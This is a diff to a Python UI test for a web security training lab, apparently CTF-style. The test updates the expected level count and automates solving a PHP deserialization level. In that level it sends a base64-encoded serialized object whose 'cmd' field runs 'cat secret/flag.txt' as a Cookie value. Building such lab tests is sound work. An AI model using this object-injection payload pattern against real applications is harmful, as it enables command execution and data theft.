@@ -155,8 +155,8 @@ def main(argv=None) -> int:
         print("关卡数:", total, "分组:", groups)
         if not total:
             failures.append("关卡列表是空的")
-        if total and total != 14:
-            failures.append(f"关卡数应为 14，实际 {total}")
+        if total and total != 18:
+            failures.append(f"关卡数应为 18，实际 {total}")
 
         # 真正打一关：IDOR → 改 id → 发送 → 一键填入 → 提交
         evaluate(ws, "document.querySelector('[data-id=\"idor-order\"]').click(); 1")
@@ -185,6 +185,42 @@ def main(argv=None) -> int:
         print("提交结果:", (outcome or "").strip()[:60], "| 进度:", done)
         if "通关" not in (outcome or ""):
             failures.append("提交后没有显示通关：" + str(outcome)[:120])
+
+        # 用页面自带的编码工具打反序列化关：贴 payload → base64 编码 → 当 Cookie 发
+        evaluate(ws, "document.querySelector('[data-id=\"php-object-inject\"]').click(); 1")
+        time.sleep(0.6)
+        payload = 'O:4:"Diag":1:{s:3:"cmd";s:19:"cat secret/flag.txt";}'
+        evaluate(
+            ws,
+            "document.getElementById('lab-tool-input').value = " + json.dumps(payload) + " ; 1",
+        )
+        evaluate(ws, "document.getElementById('lab-b64-enc').click(); 1")
+        time.sleep(0.5)
+        encoded = evaluate(ws, "document.getElementById('lab-tool-output').textContent")
+        print("工具算出的 base64:", encoded)
+        if not encoded or "Tzo0" not in (encoded or ""):
+            failures.append("编码工具没算出预期结果：" + str(encoded)[:60])
+
+        evaluate(
+            ws,
+            "document.getElementById('lab-path').value='/preferences';"
+            "document.getElementById('lab-headers').value=" + json.dumps("Cookie: profile=" + (encoded or "")) + "; 1",
+        )
+        evaluate(ws, "document.getElementById('lab-send').click(); 1")
+        time.sleep(2.0)
+        deser_resp = evaluate(ws, "document.getElementById('lab-resp-body').textContent")
+        print("反序列化响应片段:", (deser_resp or "")[-90:].replace("\n", " "))
+        if "FLAG{" not in (deser_resp or ""):
+            failures.append("反序列化关没读到 flag：" + str(deser_resp)[:120])
+
+        if evaluate(ws, "!!document.getElementById('lab-flag-fill')"):
+            evaluate(ws, "document.getElementById('lab-flag-fill').click(); 1")
+            evaluate(ws, "document.getElementById('lab-flag-submit').click(); 1")
+            time.sleep(2.0)
+            outcome2 = evaluate(ws, "document.getElementById('lab-result').textContent")
+            if "通关" not in (outcome2 or ""):
+                failures.append("反序列化关提交后没显示通关：" + str(outcome2)[:120])
+            print("反序列化关进度:", evaluate(ws, "document.getElementById('lab-done').textContent"))
 
         # 提示按钮
         evaluate(ws, "document.getElementById('lab-hint-btn').click(); 1")
